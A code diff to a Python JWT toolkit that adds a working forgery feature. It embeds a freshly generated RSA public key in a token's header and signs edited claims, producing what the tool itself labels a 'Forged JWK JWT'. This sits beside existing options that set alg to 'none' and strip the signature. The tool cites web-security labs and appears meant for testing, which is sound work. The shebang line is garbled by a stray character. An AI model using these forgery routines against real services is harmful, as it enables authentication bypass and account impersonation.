@@ -1,4 +1,4 @@
-#!/usr/bin/env python3
+│#!/usr/bin/env python3
 """
 jwttk — JWT Toolkit & Interactive Editor
 ========================================
@@ -8,7 +8,8 @@ jwttk — JWT Toolkit & Interactive Editor
 Offline CLI static analyzer and interactive header/payload editor for JSON
 Web Tokens. Decodes header and payload, flags common misconfigurations seen in
 real-world APIs and in the PortSwigger Web Security Academy "JWT attacks" labs,
-and supports interactive claim editing and HMAC signing (HS256/HS384/HS512).
+and supports interactive claim editing, HMAC signing (HS256/HS384/HS512), and
+JWK header injection with ephemeral RSA key signing (RS256/RS384/RS512).
 
 Usage:
     python3 jwttk.py "<token>"
@@ -41,6 +42,13 @@ from rich.prompt import Prompt
 from rich.table import Table
 from rich.text import Text
 
+try:
+    from cryptography.hazmat.primitives import hashes
+    from cryptography.hazmat.primitives.asymmetric import padding, rsa
+    HAS_CRYPTOGRAPHY = True
+except ImportError:
+    HAS_CRYPTOGRAPHY = False
+
 # Primary console outputs to stdout; secondary console outputs to stderr
 # so --json mode can keep stdout strictly reserved for parseable JSON.
 console = Console()
@@ -70,6 +78,12 @@ HMAC_ALGS = {
     "HS256": hashlib.sha256,
     "HS384": hashlib.sha384,
     "HS512": hashlib.sha512,
+}
+
+RSA_ALGS = {
+    "RS256": hashes.SHA256 if HAS_CRYPTOGRAPHY else None,
+    "RS384": hashes.SHA384 if HAS_CRYPTOGRAPHY else None,
+    "RS512": hashes.SHA512 if HAS_CRYPTOGRAPHY else None,
 }
 
 
@@ -114,14 +128,25 @@ class InspectionResult:
 
 def b64url_decode(segment: str) -> bytes:
     """Decode a Base64URL segment by restoring omitted '=' padding characters."""
-    padding = "=" * (-len(segment) % 4)
-    return base64.urlsafe_b64decode(segment + padding)
+    padding_str = "=" * (-len(segment) % 4)
+    return base64.urlsafe_b64decode(segment + padding_str)
+
+
+def b64url_encode_bytes(raw: bytes) -> str:
+    """Encode raw bytes as unpadded Base64URL."""
+    return base64.urlsafe_b64encode(raw).rstrip(b"=").decode("ascii")
 
 
 def b64url_encode(data: dict[str, Any]) -> str:
     """Serialize a dictionary to compact JSON and encode as unpadded Base64URL."""
     raw = json.dumps(data, separators=(",", ":"), ensure_ascii=False).encode("utf-8")
-    return base64.urlsafe_b64encode(raw).rstrip(b"=").decode("ascii")
+    return b64url_encode_bytes(raw)
+
+
+def int_to_b64url(val: int) -> str:
+    """Convert a positive integer (e.g. RSA modulus/exponent) to unpadded Base64URL."""
+    byte_len = (val.bit_length() + 7) // 8
+    return b64url_encode_bytes(val.to_bytes(byte_len, "big"))
 
 
 def build_jwt(header: dict[str, Any], payload: dict[str, Any], signature_b64: str) -> str:
@@ -138,7 +163,42 @@ def sign_jwt_hmac(header: dict[str, Any], payload: dict[str, Any], secret: str) 
 
     signing_input = f"{b64url_encode(header)}.{b64url_encode(payload)}".encode("ascii")
     sig = hmac.new(secret.encode("utf-8"), signing_input, digest_fn).digest()
-    return base64.urlsafe_b64encode(sig).rstrip(b"=").decode("ascii")
+    return b64url_encode_bytes(sig)
+
+
+def inject_jwk_and_sign_rsa(header: dict[str, Any], payload: dict[str, Any]) -> str:
+    """
+    Generate an ephemeral 2048-bit RSA keypair, embed its public JWK into
+    header['jwk'], and sign the JWT using RS256/RS384/RS512.
+    """
+    if not HAS_CRYPTOGRAPHY:
+        raise RuntimeError(
+            "The 'cryptography' package is required for RSA JWK injection. "
+            "Install it with: pip install cryptography"
+        )
+
+    alg = str(header.get("alg", "")).upper()
+    if alg not in RSA_ALGS:
+        alg = "RS256"
+        header["alg"] = alg
+
+    private_key = rsa.generate_private_key(public_exponent=65537, key_size=2048)
+    public_numbers = private_key.public_key().public_numbers()
+
+    jwk: dict[str, Any] = {
+        "kty": "RSA",
+        "e": int_to_b64url(public_numbers.e),
+        "n": int_to_b64url(public_numbers.n),
+    }
+    if "kid" in header and header["kid"] is not None:
+        jwk["kid"] = header["kid"]
+
+    header["jwk"] = jwk
+
+    signing_input = f"{b64url_encode(header)}.{b64url_encode(payload)}".encode("ascii")
+    hash_cls = RSA_ALGS[alg]
+    sig = private_key.sign(signing_input, padding.PKCS1v15(), hash_cls())
+    return b64url_encode_bytes(sig)
 
 
 def split_jwt(token: str) -> tuple[str, str, str]:
@@ -473,7 +533,7 @@ def render(result: InspectionResult, raw_token: str, out: Console = console) -> 
 # --------------------------------------------------------------------------
 
 def interactive_menu(result: InspectionResult, current_token: str) -> tuple[InspectionResult, str]:
-    """Provide an interactive CLI loop to edit claims, sign with HMAC, and re-encode the JWT."""
+    """Provide an interactive CLI loop to edit claims, sign with HMAC/RSA, and re-encode the JWT."""
     while True:
         console.print()
         console.print(
@@ -482,6 +542,7 @@ def interactive_menu(result: InspectionResult, current_token: str) -> tuple[Insp
                 "[bold cyan]2[/bold cyan] - Edit [bold]alg[/bold] in header\n"
                 "[bold cyan]3[/bold cyan] - Re-run check & show updated token\n"
                 "[bold cyan]4[/bold cyan] - Sign JWT with HMAC secret (HS256/HS384/HS512)\n"
+                "[bold cyan]5[/bold cyan] - Inject JWK & sign with generated RSA key (RS256/RS384/RS512)\n"
                 "[bold cyan]0[/bold cyan] - Exit",
                 title="Interactive JWT Menu",
                 expand=False,
@@ -489,7 +550,7 @@ def interactive_menu(result: InspectionResult, current_token: str) -> tuple[Insp
             )
         )
 
-        choice = Prompt.ask("Select an option", choices=["1", "2", "3", "4", "0"], default="0")
+        choice = Prompt.ask("Select an option", choices=["1", "2", "3", "4", "5", "0"], default="0")
 
         if choice == "1":
             current_sub = result.payload.get("sub", "<not set>")
@@ -501,7 +562,7 @@ def interactive_menu(result: InspectionResult, current_token: str) -> tuple[Insp
 
         elif choice == "2":
             current_alg = result.header.get("alg", "<not set>")
-            new_alg = Prompt.ask(f"New 'alg' value (current: {current_alg!r}, e.g. none / None / HS256)")
+            new_alg = Prompt.ask(f"New 'alg' value (current: {current_alg!r}, e.g. none / HS256 / RS256)")
             result.header["alg"] = new_alg
             if new_alg.strip().lower() == "none":
                 strip_sig = Prompt.ask(
@@ -527,6 +588,18 @@ def interactive_menu(result: InspectionResult, current_token: str) -> tuple[Insp
                 console.print(f"[green]Signed JWT with {result.header.get('alg')}[/green]")
                 print_copyable_token("Signed JWT", current_token, style="bold green")
             except ValueError as e:
+                console.print(f"[bold red]Error:[/bold red] {e}")
+
+        elif choice == "5":
+            try:
+                result.signature_b64 = inject_jwk_and_sign_rsa(result.header, result.payload)
+                current_token = build_jwt(result.header, result.payload, result.signature_b64)
+                console.print(
+                    f"[green]Embedded RSA public JWK into header and signed JWT with "
+                    f"{result.header.get('alg')}[/green]"
+                )
+                print_copyable_token("Forged JWK JWT", current_token, style="bold green")
+            except RuntimeError as e:
                 console.print(f"[bold red]Error:[/bold red] {e}")
 
         elif choice == "0":
@@ -556,7 +629,7 @@ def main() -> int:
     """Parse CLI arguments, execute inspection/menu workflow, and return exit code."""
     parser = argparse.ArgumentParser(
         description="Offline JWT toolkit & interactive editor: decode, flag risky patterns, "
-                    "edit 'sub' / 'alg', and sign with HMAC interactively."
+                    "edit 'sub' / 'alg', sign with HMAC, and inject JWK + RSA sign interactively."
     )
     parser.add_argument(
         "token", nargs="?",
